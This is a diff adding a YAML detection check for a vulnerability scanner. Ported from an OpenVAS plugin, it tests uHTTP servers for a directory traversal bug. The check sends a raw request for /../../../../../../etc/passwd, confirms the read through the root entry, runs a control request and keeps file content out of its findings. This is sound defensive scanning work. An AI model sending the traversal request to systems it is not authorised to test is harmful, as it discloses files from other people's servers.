@@ -1,0 +1,121 @@
+# uHTTP Server (uhttps) <= 0.1.0-alpha directory traversal.
+#
+# The server joins the request path to its document root without removing
+# dot-dot segments, so GET /../../../../../../etc/passwd returns the file.
+#
+# Better than the NASL:
+#   - Gate: the server banner must be "uhttps" (checked on a plain request).
+#   - A control request (the directory replaced by a random absent one) must come
+#     back WITHOUT file content, so a blanket responder or honeypot is not
+#     reported (fail-closed: no control reply, no finding).
+#   - No file content is put in the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_uHTTP_38986.nasl (GPL-2.0-only).
+uid: 87d9e535-836e-47d6-bbba-04073cb350b2
+name: "uHTTP Server directory traversal file disclosure"
+description: |
+  Tests a uHTTP server (Server: uhttps) for the directory traversal that lets
+  an unauthenticated client read files outside the document root. The feed
+  first checks the Server banner, then sends a raw GET request for
+  /../../../../../../etc/passwd (verbatim, so the dot-dot segments are not
+  normalised). The root entry of /etc/passwd in the reply confirms the read. A
+  control request with an absent random directory in place of etc must not
+  return file content, so a server that answers every request with the same
+  content is not reported. Only /etc/passwd is read and no file content is
+  included in the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [uhttp, web-server, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/38986"
+  # OpenVAS/Greenbone NASL 2010/gb_uHTTP_38986.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {connected: false, banner: ""}
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: banner
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: gate
+
+  - id: gate-check
+    action: script
+    code: |
+      type_of(gate.banner) == "string" && egrep("(?mi)^server: *uhttps", gate.banner) != ""
+    store_as: is_uhttp
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "is_uhttp"
+    store_as: probe
+
+  - id: content
+    action: script
+    code: |
+      type_of(probe.banner) == "string" && ereg("^HTTP/1\\.[01] 200", probe.banner) && egrep("(?m)^root:[^:\\r\\n]*:0:[0-9]+:", probe.banner) != ""
+    condition: "is_uhttp"
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /../../../../../../noctis-{{oob_token}}/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "is_uhttp && hit"
+    store_as: ctrl
+
+  - id: control-content
+    action: script
+    code: |
+      type_of(ctrl.banner) != "string" || egrep("(?m)^[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:", ctrl.banner) != ""
+    condition: "is_uhttp && hit"
+    store_as: ctrl_hit
+
+  # source is the request path, never the reply: the file content must not become evidence.
+  - id: path
+    action: set_var
+    var_name: req_path
+    var_value: "/../../../../../../etc/passwd"
+
+  - id: report
+    action: match
+    source: req_path
+    pattern: "passwd$"
+    condition: "is_uhttp && hit && ctrl.connected && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "uHTTP Server directory traversal file disclosure"
+        description: "An unauthenticated request with dot-dot segments returned the root entry of /etc/passwd from a uHTTP server, while the same request for an absent directory did not. Any file the server account can read can be retrieved the same way."
+        remediation: "Upgrade uHTTP to a release that rejects dot-dot segments, or replace it, and restrict the file access of the server account."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /../../../../../../etc/passwd on port {{port}} returned a system file (root entry of /etc/passwd); control for an absent directory returned no file content"
+      stop: true
